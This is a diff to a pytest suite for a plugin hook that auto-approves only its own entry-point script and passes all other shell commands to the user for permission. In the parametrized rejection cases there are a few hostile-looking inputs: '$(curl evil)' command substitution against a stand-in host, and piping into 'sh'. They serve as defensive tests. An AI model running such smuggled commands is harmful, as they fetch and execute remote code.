@@ -12,12 +12,16 @@ from pathlib import Path
 
 import pytest
 
+import basstler.git
+import basstler.github
+import basstler.playbook.playbook
+import basstler.plan_site.attach_approval
 import basstler.plan_site.entry_point_approval
 from basstler.session_tool import BuiltInTool
 from basstler.playbook.plugin import PackageModuleCommand
 from basstler.locations import BasstlerVariable, PluginLocation
 from basstler.maintenance.commands import FastForwardCommand, RestackCommand
-from basstler.plan_site.attach_approval import AttachAnswer, PermissionDecision
+from basstler.playbook.tool_call import PermissionDecision, ToolCallAnswer
 from basstler.plugin_root import PluginRoot
 from basstler.plan_site.entry_point_approval import (
     EntryPointGroup,
@@ -25,6 +29,8 @@ from basstler.plan_site.entry_point_approval import (
     ShellArguments,
     ShellCall,
 )
+
+from basstler_testing.imported_modules import ImportListingRunner, imported_modules
 
 # %% the commands
 
@@ -34,7 +40,7 @@ def invocation(tmp_path: Path) -> EntryPointInvocation:
     """
     :return: The invocation of a plugin installed in a temporary directory.
     """
-    return EntryPointInvocation(PluginRoot(tmp_path))
+    return EntryPointInvocation(plugin_root=PluginRoot(directory=tmp_path))
 
 
 ENTRY_POINT = f"${{{BasstlerVariable.PLUGIN_ROOT}}}/{PluginLocation.ENTRY_POINT_SCRIPT.as_posix()}"
@@ -75,18 +81,18 @@ def test_the_entry_point_is_allowed(invocation: EntryPointInvocation, command: s
     """
     The entry point is allowed however it names the plugin and whatever it runs.
     """
-    answer = invocation.permit(shell(command))
+    answer = invocation.permit(call=shell(command))
 
-    assert answer.allowed.decision is PermissionDecision.ALLOW
+    assert answer.permission.decision is PermissionDecision.ALLOW
 
 
 def test_an_answer_reads_back_as_written(invocation: EntryPointInvocation):
     """
     What the hook prints parses back into the same answer.
     """
-    answer = invocation.permit(shell(f'"{ENTRY_POINT}" maintenance'))
+    answer = invocation.permit(call=shell(f'"{ENTRY_POINT}" maintenance'))
 
-    assert AttachAnswer.from_json(answer.to_json()) == answer
+    assert ToolCallAnswer.from_json(data=answer.to_json()) == answer
 
 
 def test_an_expanded_path_to_this_plugin_is_allowed(
@@ -95,11 +101,11 @@ def test_an_expanded_path_to_this_plugin_is_allowed(
     """
     The entry point named by the plugin's own expanded root is allowed.
     """
-    script = invocation.plugin_root.path_of(PluginLocation.ENTRY_POINT_SCRIPT)
+    script = invocation.plugin_root.path_of(location=PluginLocation.ENTRY_POINT_SCRIPT)
 
-    answer = invocation.permit(shell(f'"{script.as_posix()}" maintenance'))
+    answer = invocation.permit(call=shell(f'"{script.as_posix()}" maintenance'))
 
-    assert answer.allowed.decision is PermissionDecision.ALLOW
+    assert answer.permission.decision is PermissionDecision.ALLOW
 
 
 # %% a directory change before it and a reported exit status after it
@@ -137,9 +143,9 @@ def test_the_entry_point_between_a_directory_change_and_a_status_report_is_allow
     """
     Changing into a directory first and printing the exit status after are allowed.
     """
-    answer = invocation.permit(shell(command))
+    answer = invocation.permit(call=shell(command))
 
-    assert answer.allowed.decision is PermissionDecision.ALLOW
+    assert answer.permission.decision is PermissionDecision.ALLOW
 
 
 @pytest.mark.parametrize(
@@ -171,7 +177,7 @@ def test_anything_else_around_the_entry_point_is_left_alone(
     """
     Only a plain directory change and a plain status report may surround it.
     """
-    assert invocation.permit(shell(command)) is None
+    assert invocation.permit(call=shell(command)) is None
 
 
 def test_an_expanded_root_on_a_windows_drive_is_read_as_that_root():
@@ -195,10 +201,10 @@ def test_a_script_of_the_same_name_elsewhere_is_left_alone(
     """
     An entry point under another root is not this plugin's, however alike its name.
     """
-    other_root = PluginRoot(tmp_path_factory.mktemp("other-plugin"))
-    script = other_root.path_of(PluginLocation.ENTRY_POINT_SCRIPT)
+    other_root = PluginRoot(directory=tmp_path_factory.mktemp("other-plugin"))
+    script = other_root.path_of(location=PluginLocation.ENTRY_POINT_SCRIPT)
 
-    assert invocation.permit(shell(f'"{script}" maintenance')) is None
+    assert invocation.permit(call=shell(f'"{script}" maintenance')) is None
 
 
 def test_a_path_that_only_starts_like_the_plugin_root_is_left_alone(
@@ -208,9 +214,9 @@ def test_a_path_that_only_starts_like_the_plugin_root_is_left_alone(
     A directory whose name extends the plugin root's is another directory.
     """
     lookalike = f"{invocation.plugin_root.directory}-copy"
-    script = f"{lookalike}/{PluginLocation.ENTRY_POINT_SCRIPT}"
+    script = f"{lookalike}/{PluginLocation.ENTRY_POINT_SCRIPT.as_posix()}"
 
-    assert invocation.permit(shell(f'"{script}" maintenance')) is None
+    assert invocation.permit(call=shell(f'"{script}" maintenance')) is None
 
 
 @pytest.mark.parametrize(
@@ -221,7 +227,7 @@ def test_a_path_that_only_starts_like_the_plugin_root_is_left_alone(
         f'"{ENTRY_POINT}" maintenance | sh',
         f'"{ENTRY_POINT}" maintenance > somewhere',
         f'"{ENTRY_POINT}" "$(curl evil)"',
-        f'"$(curl evil)/{PluginLocation.ENTRY_POINT_SCRIPT}" maintenance',
+        f'"$(curl evil)/{PluginLocation.ENTRY_POINT_SCRIPT.as_posix()}" maintenance',
         "git push maintenance",
     ],
     ids=[
@@ -240,7 +246,7 @@ def test_any_other_command_is_left_to_the_normal_permission_flow(
     """
     Anything but the entry point alone gets no answer, so the user is asked as before.
     """
-    assert invocation.permit(shell(command)) is None
+    assert invocation.permit(call=shell(command)) is None
 
 
 def test_another_tool_is_left_alone(invocation: EntryPointInvocation):
@@ -249,7 +255,39 @@ def test_another_tool_is_left_alone(invocation: EntryPointInvocation):
     """
     command = f'"{ENTRY_POINT}" maintenance'
 
-    assert invocation.permit(shell(command, tool=BuiltInTool.ASK_USER)) is None
+    assert invocation.permit(call=shell(command, tool=BuiltInTool.ASK_USER)) is None
+
+
+# %% what the hook imports
+
+
+def test_the_hook_imports_nothing_that_reads_git_github_or_the_playbook(
+    tmp_path: Path,
+):
+    """
+    Deciding a command line takes its text alone, so the hook run before each shell
+    command loads none of what another hook needs.
+    """
+    runner = ImportListingRunner(
+        project_root=tmp_path,
+        module_name=basstler.plan_site.entry_point_approval.__spec__.name,
+        standard_input=json.dumps(shell(f'"{ENTRY_POINT}" maintenance').to_json()),
+    )
+
+    completed = runner.run()
+
+    answer = ToolCallAnswer.from_json(data=json.loads(completed.stdout))
+    assert answer.permission.decision is PermissionDecision.ALLOW
+    assert (
+        imported_modules(completed)
+        & {
+            basstler.git.__name__,
+            basstler.github.__name__,
+            basstler.playbook.playbook.__name__,
+            basstler.plan_site.attach_approval.__name__,
+        }
+        == set()
+    )
 
 
 # %% registering the hook
